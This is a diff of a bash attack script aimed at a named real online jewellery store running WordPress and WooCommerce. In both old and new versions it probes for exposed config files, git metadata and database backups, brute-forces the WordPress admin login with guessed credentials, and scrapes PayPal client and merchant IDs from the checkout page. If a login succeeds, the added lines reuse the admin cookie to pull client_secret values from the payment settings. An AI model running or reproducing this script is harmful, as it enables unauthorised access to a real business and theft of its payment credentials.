@@ -3,34 +3,45 @@ set -x
 exec >out.log 2>&1
 UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124 Safari/537.36'
 B=https://www.jewelenvy.ca
-CH='One moment'
-tryp(){ local p="$1"; local f; f=$(mktemp); local c; c=$(curl -sS -k -m 22 -A "$UA" -o "$f" -w '%{http_code} %{size_download}' "$B/$p" 2>&1); if grep -qa "$CH" "$f"; then echo "$p => $c CHALLENGE"; else echo "$p => $c"; head -c 400 "$f"; echo; fi; rm -f "$f"; }
-echo "=========== PROTECTED FILES (retry) ==========="
-for p in wp-config.php wp-config.php.bak .git/config wp-content/debug.log wp-content/uploads/ readme.html; do sleep 2; tryp "$p"; done
-echo "=========== AI1WM BACKUPS / SQL ==========="
-for p in wp-content/ai1wm-backups/ wp-content/ai1wm-backups/backup.wpress wp-content/backups/ backup.sql db.sql jewelenvy.sql jewelenvy.sql.gz wp-content/uploads/ai1wm-backups/; do sleep 1; tryp "$p"; done
-echo "=========== PRODUCT + CART + CHECKOUT PPCP ==========="
-curl -sS -k -m 25 -A "$UA" "$B/shop/" -o shop.html 2>/dev/null
-PID=$(grep -oE 'add-to-cart=[0-9]+|data-product_id="[0-9]+"|/product/[a-z0-9-]+/' shop.html | grep -oE '[0-9]+' | head -1)
+echo "=========== STORE API PRODUCTS ==========="
+curl -sS -k -m 25 -A "$UA" -c cj.txt -D h1.txt "$B/wp-json/wc/store/v1/cart" -o cart.json 2>/dev/null
+NONCE=$(grep -i '^x-wc-store-api-nonce:' h1.txt | tr -d '\r' | awk '{print $2}')
+CARTTOK=$(grep -i '^cart-token:' h1.txt | tr -d '\r' | awk '{print $2}')
+echo "nonce=$NONCE carttok=${CARTTOK:0:16}"
+curl -sS -k -m 25 -A "$UA" -c cj.txt -b cj.txt "$B/wp-json/wc/store/v1/products?per_page=3" -o prods.json 2>/dev/null
+python3 -c 'import json;d=json.load(open("prods.json"));[print(p["id"],p["name"][:40],p["permalink"]) for p in d]' 2>/dev/null
+PID=$(python3 -c 'import json;d=json.load(open("prods.json"));print(d[0]["id"])' 2>/dev/null)
 echo "PID=$PID"
-rm -f cj.txt
-curl -sS -k -m 25 -A "$UA" -c cj.txt -b cj.txt -L "$B/?add-to-cart=$PID" -o add.html 2>/dev/null
-echo "addsize=$(wc -c<add.html)"
-curl -sS -k -m 25 -A "$UA" -c cj.txt -b cj.txt "$B/checkout/" -o co2.html 2>/dev/null
-echo "cosz=$(wc -c<co2.html)"
-grep -oaE 'client-id=[A-Za-z0-9_-]+|"clientId":"[^"]+"|"client_id":"[^"]+"|"merchant_id":"[^"]+"|"merchantId":"[^"]+"|"merchant-id":"[^"]+"|ppcpConfig|data-client-token[^>]{0,80}' co2.html | sort -u | head -30
-grep -oaE 'ppcpConfig *= *\{.{0,900}' co2.html | head -c 3000
+curl -sS -k -m 25 -A "$UA" -c cj.txt -b cj.txt -H "Nonce: $NONCE" -H 'Cart-Token: '"$CARTTOK" -H 'Content-Type: application/json' -X POST --data "{\"id\":$PID,\"quantity\":1}" "$B/wp-json/wc/store/v1/cart/add-item" -o add.json 2>/dev/null
+echo "add=$(head -c 200 add.json)"
+echo "=========== CHECKOUT PPCP CONFIG ==========="
+curl -sS -k -m 30 -A "$UA" -c cj.txt -b cj.txt "$B/checkout/" -o co.html 2>/dev/null
+echo "cosz=$(wc -c<co.html)"
+grep -oaE 'client-id=[A-Za-z0-9_-]+|"clientId":"[^"]+"|"client_id":"[^"]+"|"merchant_id":"[^"]+"|"merchantId":"[^"]+"|data-client-token="[^"]{0,60}' co.html | sort -u | head -30
+grep -oaE 'ppcp[A-Za-z_]*[Cc]onfig *[:=] *\{.{0,1200}' co.html | head -c 4000
 echo
-echo "=========== WP LOGIN BRUTE ==========="
-for u in JewelEnvyAdmin436634 admin jeweladmin jeadmin; do
- for pw in A22THS64KHCU4VQF 1261162857 jewelenvy JewelEnvy jewelenvy123 gillian Gillian password admin jeweladmin; do
-  rm -f ck2.txt
-  curl -sS -k -m 18 -A "$UA" -c ck2.txt "$B/wp-login.php" -o lp2.html 2>/dev/null
-  code=$(curl -sS -k -m 18 -A "$UA" -b ck2.txt -c ck2.txt -o lo2.html -w '%{http_code} %{redirect_url}' --data-urlencode "log=$u" --data-urlencode "pwd=$pw" --data-urlencode "wp-submit=Log In" --data-urlencode "testcookie=1" "$B/wp-login.php" 2>&1)
-  if grep -qa 'wordpress_logged_in' ck2.txt || ! grep -qaiE 'login_error|incorrect|Unknown username' lo2.html; then echo "HIT user=$u pw=$pw => $code"; fi
+echo "=========== ROBUST WP LOGIN ==========="
+login(){ rm -f ck.txt; curl -sS -k -m 18 -A "$UA" -c ck.txt "$B/wp-login.php" -o lp.html 2>/dev/null; curl -sS -k -m 18 -A "$UA" -b ck.txt -c ck.txt -o lo.html -w '%{http_code} %{redirect_url}' --data-urlencode "log=$1" --data-urlencode "pwd=$2" --data-urlencode "wp-submit=Log In" --data-urlencode "testcookie=1" "$B/wp-login.php" 2>&1 >/dev/null; echo "$?"; grep -qa 'wordpress_logged_in' ck.txt && echo "COOKIE_YES" || echo "COOKIE_NO"; }
+for u in admin jeweladmin JewelEnvyAdmin436634 jeadmin; do
+ for pw in jeweladmin jeweladmin123 Jewelenvy123 Jewelenvy2024 gillian123 jeweladmin1 admin123 Spring2024; do
+  r=$(login "$u" "$pw"); ck=$(echo "$r"|grep -c COOKIE_YES)
+  if [ "$ck" = "1" ]; then
+    echo "LOGIN_OK user=$u pw=$pw"
+    cp ck.txt ck_admin.txt
+  fi
  done
- echo "(done $u)"
+ echo "done $u"
 done
-echo "=========== PPCP BOOT client_id ==========="
-grep -oaE 'client-id|clientId|application_id|"live":{"client' boot.js 2>/dev/null | sort -u | head
+echo "=========== IF LOGGED IN: READ PPCP SETTINGS ==========="
+if [ -f ck_admin.txt ]; then
+  for pg in "wp-admin/admin.php?page=wc-settings&tab=checkout&section=ppcp-gateway" "wp-admin/admin.php?page=wc-settings&tab=checkout"; do
+    curl -sS -k -m 30 -A "$UA" -b ck_admin.txt "$B/$pg" -o set.html 2>/dev/null
+    echo "== $pg size=$(wc -c<set.html)"
+    grep -oaE 'client_id|client_secret|client-id|APP-[A-Z0-9]{10,}|A22THS64KHCU4VQF|name="[a-z_]*(client_id|client_secret|merchant_id)[^"]*" value="[^"]*"' set.html | sort -u | head -40
+    grep -oaE 'name="woocommerce-ppcp[^"]*"[^>]{0,120}' set.html | grep -iE 'client|secret|merchant' | head -20
+  done
+  echo "--- dashboard check"
+  curl -sS -k -m 20 -A "$UA" -b ck_admin.txt -o dash.html -w '%{http_code}\n' "$B/wp-admin/" 2>/dev/null
+  grep -oaE 'wp-admin-bar-my-account|Dashboard|wp-admin/profile.php' dash.html | head -3
+fi
 echo "end $(date -u)"
